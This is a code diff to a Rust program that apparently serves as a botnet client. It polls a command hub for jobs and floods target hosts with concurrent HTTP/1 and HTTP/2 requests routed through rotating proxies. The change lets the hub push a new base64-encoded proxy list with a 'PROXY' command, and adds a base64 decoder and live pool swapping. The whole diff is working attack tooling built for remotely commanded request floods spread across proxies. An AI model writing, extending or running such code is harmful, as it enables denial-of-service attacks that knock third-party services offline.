@@ -23,6 +23,15 @@ use tokio::sync::Mutex;
 use tokio::time::{sleep, timeout, Duration, Instant};
 use tokio_rustls::TlsConnector;
 
+/// Shared, hot-swappable proxy pool. The hub can push a new list at any time
+/// (`PROXY <b64>`) and every new request picks from the fresh pool without a
+/// restart. Old in-flight sessions keep the old snapshot until they finish.
+type PoolHandle = Arc<std::sync::RwLock<Arc<Pool>>>;
+
+fn pool_snapshot(h: &PoolHandle) -> Arc<Pool> {
+    h.read().map(|g| g.clone()).unwrap_or_else(|e| e.into_inner().clone())
+}
+
 // ------------------------------------------------------------------ config
 
 #[derive(Clone)]
@@ -195,6 +204,10 @@ fn parse_proxy(line: &str) -> Option<(Scheme, String, u16, Option<String>)> {
 impl Pool {
     fn load(path: &str, cooldown_ms: u64) -> Pool {
         let txt = std::fs::read_to_string(path).unwrap_or_default();
+        Pool::parse(&txt, cooldown_ms, path)
+    }
+
+    fn parse(txt: &str, cooldown_ms: u64, src: &str) -> Pool {
         let mut seen = std::collections::HashSet::new();
         let mut list = Vec::new();
         let (mut h, mut s5, mut s4) = (0usize, 0usize, 0usize);
@@ -228,7 +241,7 @@ impl Pool {
             h,
             s5,
             s4,
-            path
+            src
         );
         Pool {
             list,
@@ -321,6 +334,42 @@ impl Pool {
             .filter(|p| p.cool_until.load(Ordering::Relaxed) <= now)
             .count()
     }
+}
+
+// ------------------------------------------------------------------ base64
+
+/// Minimal base64 decoder (standard alphabet, padding optional). Returns None
+/// if the input contains an invalid character.
+fn base64_decode(s: &str) -> Option<Vec<u8>> {
+    #[inline]
+    fn val(c: u8) -> Option<u8> {
+        match c {
+            b'A'..=b'Z' => Some(c - b'A'),
+            b'a'..=b'z' => Some(c - b'a' + 26),
+            b'0'..=b'9' => Some(c - b'0' + 52),
+            b'+' | b'-' => Some(62),
+            b'/' | b'_' => Some(63),
+            _ => None,
+        }
+    }
+    let bytes: Vec<u8> = s.bytes().filter(|c| !c.is_ascii_whitespace()).collect();
+    let mut out = Vec::with_capacity(bytes.len() * 3 / 4);
+    let mut acc: u32 = 0;
+    let mut bits = 0u32;
+    for c in bytes {
+        if c == b'=' {
+            break;
+        }
+        let v = val(c)? as u32;
+        acc = (acc << 6) | v;
+        bits += 6;
+        if bits >= 8 {
+            bits -= 8;
+            out.push((acc >> bits) as u8);
+            acc &= (1 << bits) - 1;
+        }
+    }
+    Some(out)
 }
 
 // ------------------------------------------------------------------ tls
@@ -880,7 +929,7 @@ async fn one_request(rt: &JobRt, pool: &Pool, cfg: &Cfg) -> Result<(), String> {
     Ok(())
 }
 
-async fn run_job(rt: Arc<JobRt>, pool: Arc<Pool>, cfg: Arc<Cfg>) {
+async fn run_job(rt: Arc<JobRt>, pool: PoolHandle, cfg: Arc<Cfg>) {
     let conc = rt.job_concurrent.max(1);
     let conns = conc
         .saturating_mul(cfg.slot_factor.max(1))
@@ -923,7 +972,8 @@ async fn run_job(rt: Arc<JobRt>, pool: Arc<Pool>, cfg: Arc<Cfg>) {
                 }
             } else {
                 while !rt2.stop.load(Ordering::Relaxed) && Instant::now() < rt2.deadline {
-                    match one_request(&rt2, &pool2, &cfg2).await {
+                    let snap = pool_snapshot(&pool2);
+                    match one_request(&rt2, &snap, &cfg2).await {
                         Ok(()) => {
                             rt2.ok.fetch_add(1, Ordering::Relaxed);
                         }
@@ -1024,13 +1074,16 @@ fn build_h2_request(job: &Job, uri: &str) -> Option<http::Request<()>> {
 
 async fn h2_session(
     rt: Arc<JobRt>,
-    pool: Arc<Pool>,
+    pool: PoolHandle,
     cfg: Arc<Cfg>,
     interval_ms: u64,
 ) -> Result<(), String> {
     use bytes::Bytes;
     let to = Duration::from_millis(cfg.req_timeout_ms);
     let job = rt.job.clone();
+    // Snapshot the pool for the lifetime of this h2 session: a hub push
+    // (PROXY ...) swaps the handle but never invalidates a live session.
+    let pool = pool_snapshot(&pool);
     let p = pool.pick_for_request(cfg.max_reqs_per_proxy).ok_or("no proxies")?;
     let p_idx = pool.index_of(p);
     let stream = tunnel(p, &job.host, job.port, job.tls, to, true).await?;
@@ -1160,7 +1213,7 @@ type Jobs = Arc<Mutex<HashMap<String, Arc<JobRt>>>>;
 async fn handle_line(
     line: &str,
     sock: &mut (impl AsyncWrite + Unpin),
-    pool: &Arc<Pool>,
+    pool: &PoolHandle,
     cfg: &Arc<Cfg>,
     jobs: &Jobs,
 ) -> std::io::Result<()> {
@@ -1201,13 +1254,33 @@ async fn handle_line(
         } else if let Some(st) = m.get(jid) {
             st.stop.store(true, Ordering::Relaxed);
         }
+    } else if let Some(rest) = line.strip_prefix("PROXY ") {
+        // Hub pushes a fresh proxy list: `PROXY <base64 of "scheme://host:port\n...">`.
+        // Hot-swap the pool; new requests use it immediately, no restart.
+        match base64_decode(rest.trim()) {
+            Some(raw) => {
+                let txt = String::from_utf8_lossy(&raw).into_owned();
+                let np = Pool::parse(&txt, cfg.cooldown_ms, "hub");
+                let n = np.list.len();
+                if n > 0 {
+                    match pool.write() {
+                        Ok(mut g) => *g = Arc::new(np),
+                        Err(e) => *e.into_inner() = Arc::new(np),
+                    }
+                    logln!("proxy pool updated from hub: {} proxies", n);
+                } else {
+                    logln!("proxy pool update ignored: 0 valid proxies");
+                }
+            }
+            None => logln!("PROXY line: bad base64"),
+        }
     }
     // NONE / PONG / anything else: just poll again.
     sock.write_all(b"POLL\n").await?;
     sock.flush().await
 }
 
-async fn hub_loop(pool: Arc<Pool>, cfg: Arc<Cfg>) -> std::io::Result<()> {
+async fn hub_loop(pool: PoolHandle, cfg: Arc<Cfg>) -> std::io::Result<()> {
     let jobs: Jobs = Arc::new(Mutex::new(HashMap::new()));
     let stream = TcpStream::connect((cfg.hub_host.as_str(), cfg.hub_port)).await?;
     stream.set_nodelay(true).ok();
@@ -1238,14 +1311,15 @@ async fn hub_loop(pool: Arc<Pool>, cfg: Arc<Cfg>) -> std::io::Result<()> {
 
 async fn run() {
     let cfg = Arc::new(Cfg::load());
-    let pool = Arc::new(Pool::load(&cfg.proxy_file, cfg.cooldown_ms));
+    let first = Arc::new(Pool::load(&cfg.proxy_file, cfg.cooldown_ms));
+    let pool: PoolHandle = Arc::new(std::sync::RwLock::new(first));
     logln!(
         "bot start id={} geo={} hub={}:{} proxies={}",
         cfg.bot_id,
         cfg.geo,
         cfg.hub_host,
         cfg.hub_port,
-        pool.list.len()
+        pool_snapshot(&pool).list.len()
     );
     loop {
         if let Err(e) = hub_loop(pool.clone(), cfg.clone()).await {
